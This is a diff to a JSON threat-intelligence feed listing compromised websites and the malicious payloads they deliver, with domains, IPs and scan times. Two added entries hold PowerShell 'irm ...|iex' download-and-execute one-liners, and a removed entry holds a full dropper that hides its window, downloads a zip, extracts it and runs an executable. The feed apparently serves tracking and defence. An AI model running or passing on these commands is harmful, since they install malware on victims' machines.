@@ -1,5 +1,53 @@
 [
   {
+    "UrlDomain": "www.rosymugno.com",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "89.46.105.67"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/ebef772dcd64b5e4",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/ebef772dcd64b5e4'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/ebef772dcd64b5e4"
+    ],
+    "ReportId": "cmx14urcq06b00omlaqn735w1",
+    "ScannedAt": "2026-11-29T01:00:46.764000+00:00"
+  },
+  {
+    "UrlDomain": "delordcosmetics.com",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "91.108.98.237"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/f56be45e46ee6638",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=e10ef8de19605c32100e813253d3d24e5d4bc2d679abf1a5&amp;_v=29931896",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/f56be45e46ee6638'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/f56be45e46ee6638"
+    ],
+    "ReportId": "cmx14qlbl06850omlz2oaz287",
+    "ScannedAt": "2026-11-29T00:57:32.305000+00:00"
+  },
+  {
     "UrlDomain": "perezjaime.com",
     "DeliveryUrl": [],
     "PayloadUrl": [],
@@ -1323,34 +1371,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmwyceukd0gn60omlmkcltw7a",
     "ScannedAt": "2026-11-27T02:09:02.857000+00:00"
-  },
-  {
-    "UrlDomain": "wpmagazam.com.tr",
-    "DeliveryUrl": [
-      "browse-login.info",
-      "secuius.com"
-    ],
-    "PayloadUrl": [
-      "https://secuius.com/yIY"
-    ],
-    "IP": [
-      "104.21.69.181"
-    ],
-    "Related": [
-      {
-        "Value": "https://secuius.com/tk.js?ver=1.0.1",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://browse-login.info/api.php?s=6d61d3c4f0ecf193c89fbb37ccc86999b416c0289e00584d&amp;_v=29929017",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "$url = \"https://secuius[.]com/yIY\";\n$filename = \"Franz.exe\";\n$path = \"$env:TEMP\";\n$archive = Join-Path $path \"d19JSWg2.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://secuius.com/yIY"
-    ],
-    "ReportId": "cmwy9vogu0gk80omlqmmdiw5j",
-    "ScannedAt": "2026-11-27T00:58:09.268000+00:00"
   }
 ]
